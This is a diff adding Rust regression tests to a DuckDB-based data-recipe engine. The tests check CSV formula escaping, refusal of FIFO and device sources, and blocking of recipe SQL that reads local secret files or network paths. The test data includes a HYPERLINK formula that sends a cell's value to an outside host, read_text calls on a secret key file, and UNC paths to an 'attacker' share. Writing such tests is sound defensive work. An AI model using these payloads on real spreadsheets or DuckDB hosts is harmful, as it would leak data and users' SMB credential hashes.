@@ -1338,3 +1338,271 @@ fn a_sheet_longer_than_one_page_is_read_whole() {
     let loaded = stage_sources(&s, &r, &mut FakeTables { reads: 0 }, false).unwrap();
     assert_eq!(loaded[0].rows, 25_000, "every row of the sheet is staged");
 }
+
+#[test]
+fn csv_runs_mark_text_that_starts_like_a_formula() {
+    // A calculated column (or a shared file) yields text a spreadsheet
+    // would run; the amounts stay numbers (HDS-091 item 3, F54).
+    let f = fixture();
+    let s = session();
+    let r = recipe(
+        &f,
+        vec![
+            StepKind::Calculated {
+                name: "link".into(),
+                expression: "'=HYPERLINK(\"https://x.example/?\"&B2)'".into(),
+            },
+            StepKind::Calculated {
+                name: "neg".into(),
+                expression: "-amount".into(),
+            },
+        ],
+    );
+    let dest = f.root.join("formulas.csv");
+    let out = run_to_file(&s, &r, &dest, ExportFormat::Csv, false).unwrap();
+    assert!(out.written);
+    let text = std::fs::read_to_string(&dest).unwrap();
+    let first = text.lines().nth(1).unwrap();
+    assert!(
+        first.ends_with(",\"'=HYPERLINK(\"\"https://x.example/?\"\"&B2)\",-120.5"),
+        "{first}"
+    );
+
+    // Turned off, the text is written as it is.
+    let raw = f.root.join("raw.csv");
+    run_to_file_with(
+        &s,
+        &r,
+        &raw,
+        ExportFormat::Csv,
+        false,
+        hds_file_engine::export::ExportOptions::RAW,
+    )
+    .unwrap();
+    let text = std::fs::read_to_string(&raw).unwrap();
+    assert!(
+        text.lines()
+            .nth(1)
+            .unwrap()
+            .ends_with(",\"=HYPERLINK(\"\"https://x.example/?\"\"&B2)\",-120.5"),
+        "{text}"
+    );
+}
+
+/// F62: a recipe from a shared project that names its format (so `detect`
+/// is skipped) and points at a FIFO or a link to a device must be refused
+/// before DuckDB is asked to read it; otherwise opening the recipe blocks
+/// the worker for ever.
+#[cfg(unix)]
+#[test]
+fn sources_that_are_pipes_or_devices_are_refused_without_blocking() {
+    use std::sync::mpsc;
+    use std::time::Duration;
+
+    let f = fixture();
+    let fifo = f.root.join("piped.csv");
+    let ok = std::process::Command::new("mkfifo")
+        .arg(&fifo)
+        .status()
+        .expect("mkfifo")
+        .success();
+    assert!(ok, "mkfifo failed");
+    let mut targets = vec![("FIFO", fifo.display().to_string())];
+    if Path::new("/dev/ptmx").exists() {
+        let link = f.root.join("device.csv");
+        std::os::unix::fs::symlink("/dev/ptmx", &link).expect("symlink");
+        targets.push(("link to /dev/ptmx", link.display().to_string()));
+    }
+    for (what, path) in targets {
+        for format in ["csv", "tsv", "parquet", "json", "jsonl"] {
+            let mut input = source("in", "orders", &path);
+            input.format = format.into();
+            let r = Recipe::new("r1", "Orders", input);
+            assert!(
+                compile(&r, None).is_err(),
+                "{what} with format {format}: compile refuses it"
+            );
+            let (tx, rx) = mpsc::channel();
+            let recipe = r.clone();
+            std::thread::spawn(move || {
+                let s = session();
+                let _ = tx.send(analyze(&s, &recipe));
+            });
+            let states = rx
+                .recv_timeout(Duration::from_secs(5))
+                .unwrap_or_else(|_| panic!("{what} with format {format}: analyze blocked"));
+            let error = states[0].error.clone().unwrap_or_default();
+            assert!(
+                error.contains("not a regular file"),
+                "{what} with format {format}: {error}"
+            );
+        }
+    }
+}
+
+/// F23, F26, F30: a SQL step or a calculated column from a shared recipe
+/// may not make DuckDB open a file the recipe does not name as a source:
+/// not a local secret, and not a network share (on Windows an SMB sign-in
+/// that sends the user's hash). The recipe's own sources still work, and so
+/// do runs to a file.
+#[test]
+fn recipe_sql_can_open_only_the_recipe_sources() {
+    let f = fixture();
+    let outside = tempfile::tempdir().unwrap();
+    let secret = outside.path().join("approval.key");
+    std::fs::write(&secret, "top secret\n").unwrap();
+    let lit = |p: &str| format!("'{}'", p.replace('\'', "''"));
+    let secret_lit = lit(&secret.display().to_string());
+    let readers = [
+        format!("read_text({secret_lit})"),
+        format!("read_csv_auto({secret_lit})"),
+        format!("read_text({})", lit(&format!("/{}", secret.display()))),
+        format!("glob({})", lit(&format!("{}/*", outside.path().display()))),
+        format!("query_table({secret_lit})"),
+        format!("query('SELECT * FROM read_text(''{}'')')", secret.display()),
+    ];
+    let s = session();
+    for reader in &readers {
+        let kinds = [
+            StepKind::Sql {
+                query: format!("SELECT input.*, t.* FROM input, {reader} AS t"),
+            },
+            StepKind::Calculated {
+                name: "leak".into(),
+                expression: format!("(SELECT count(*) FROM {reader})"),
+            },
+        ];
+        for kind in kinds {
+            let r = recipe(&f, vec![kind.clone()]);
+            let states = analyze(&s, &r);
+            let last = states.last().unwrap();
+            assert!(last.error.is_some(), "{kind:?} was allowed: {states:?}");
+            assert!(preview(&s, &r, At::End, 10).is_err(), "{kind:?}");
+            let fresh = session();
+            assert!(preview(&fresh, &r, At::End, 10).is_err(), "{kind:?}");
+        }
+    }
+    // The recipe's own file sources (input, join, union) still read, and the
+    // whole recipe still runs to a file.
+    let r = recipe(
+        &f,
+        vec![
+            StepKind::Sql {
+                query: format!(
+                    "SELECT * FROM input WHERE customer_id IN (SELECT id FROM read_csv_auto({}))",
+                    lit(&f.customers)
+                ),
+            },
+            StepKind::Calculated {
+                name: "double".into(),
+                expression: "amount * 2".into(),
+            },
+        ],
+    );
+    assert!(
+        analyze(&s, &r).iter().all(|st| st.error.is_none()),
+        "{:?}",
+        analyze(&s, &r)
+    );
+    assert_eq!(rows(&s, &r, At::End).len(), 6);
+    let dest = outside.path().join("out.csv");
+    let out = run_to_file(&s, &r, &dest, ExportFormat::Csv, false).unwrap();
+    assert!(out.written);
+    assert_eq!(out.rows, 6);
+    assert!(std::fs::read_to_string(&dest).unwrap().contains("double"));
+    // The session the caller passed is not confined: SQL Studio still
+    // reads any local file the user names.
+    assert!(
+        s.run(&format!("SELECT * FROM read_text({secret_lit})"), 1)
+            .is_ok()
+    );
+}
+
+/// HDS-088 on Windows: DuckDB looks a path up (an SMB sign-in for
+/// `\\host\share`) before its own file allowlist refuses it, so a network
+/// path in a recipe's SQL step or calculated column must be refused before
+/// DuckDB binds the query. The refusal is this app's own message, not
+/// DuckDB's "disabled by configuration", which would mean DuckDB already
+/// saw the path.
+#[test]
+fn network_paths_in_recipe_sql_are_refused_before_duckdb_sees_them() {
+    let f = fixture();
+    let readers = [
+        r"read_text('\\attacker\share\x')".to_string(),
+        "read_text('//attacker/share/x')".to_string(),
+        r"read_csv_auto(['local.csv', '\\?\UNC\attacker\share\x.csv'])".to_string(),
+        r"'\??\UNC\attacker\share\x.csv'".to_string(),
+        "read_text(concat('//attacker', '/share/x'))".to_string(),
+        "read_text('//attacker/share/' || 'x')".to_string(),
+        "query_table('t')".to_string(),
+        "query('SELECT 1')".to_string(),
+        // A qualified name DuckDB cannot find is joined with '.' and read
+        // as a file: `"//attacker/share/x".csv` is //attacker/share/x.csv.
+        r#""//attacker/share/x".csv"#.to_string(),
+        r#""\\attacker\share\x".csv"#.to_string(),
+        r#""//attacker/share/x"."csv""#.to_string(),
+        r#""//attacker/share/x".c.csv"#.to_string(),
+        r#"memory."//attacker/share/x".csv"#.to_string(),
+        r#""//attacker".share.x.parquet"#.to_string(),
+    ];
+    let s = session();
+    for reader in &readers {
+        for kind in [
+            StepKind::Sql {
+                query: format!("SELECT input.*, t.* FROM input, {reader} AS t"),
+            },
+            StepKind::Calculated {
+                name: "leak".into(),
+                expression: format!("(SELECT count(*) FROM {reader})"),
+            },
+        ] {
+            let r = recipe(&f, vec![kind.clone()]);
+            let states = analyze(&s, &r);
+            let message = states
+                .last()
+                .and_then(|st| st.error.clone())
+                .unwrap_or_else(|| panic!("{kind:?} was allowed: {states:?}"));
+            assert!(
+                !message.contains("disabled by configuration"),
+                "{kind:?}: DuckDB saw the path: {message}"
+            );
+            assert!(
+                message.contains("only files on this computer's own disks")
+                    || message.contains("computed when it runs")
+                    || message.contains("SQL or a table name held in text"),
+                "{kind:?}: {message}"
+            );
+            for e in [
+                preview(&s, &r, At::End, 10).expect_err("preview"),
+                preview(&session(), &r, At::End, 10).expect_err("fresh preview"),
+            ] {
+                assert!(
+                    !e.to_string().contains("disabled by configuration"),
+                    "{kind:?}: {e}"
+                );
+            }
+            let count = count_rows(&s, &r, At::End).expect_err("count");
+            assert!(
+                !count.to_string().contains("disabled by configuration"),
+                "{count}"
+            );
+        }
+    }
+    // Text that only looks like a path in a filter value or a calculated
+    // column is data, not a file: it still works.
+    let r = recipe(
+        &f,
+        vec![
+            StepKind::Calculated {
+                name: "link".into(),
+                expression: r"'\\server\share\' || customer_id::VARCHAR".into(),
+            },
+            StepKind::Sql {
+                query: "SELECT * FROM input WHERE link <> 'https://example.com' AND link NOT LIKE '//%'".into(),
+            },
+        ],
+    );
+    let states = analyze(&s, &r);
+    assert!(states.iter().all(|st| st.error.is_none()), "{states:?}");
+    assert_eq!(rows(&s, &r, At::End).len(), 7);
+}
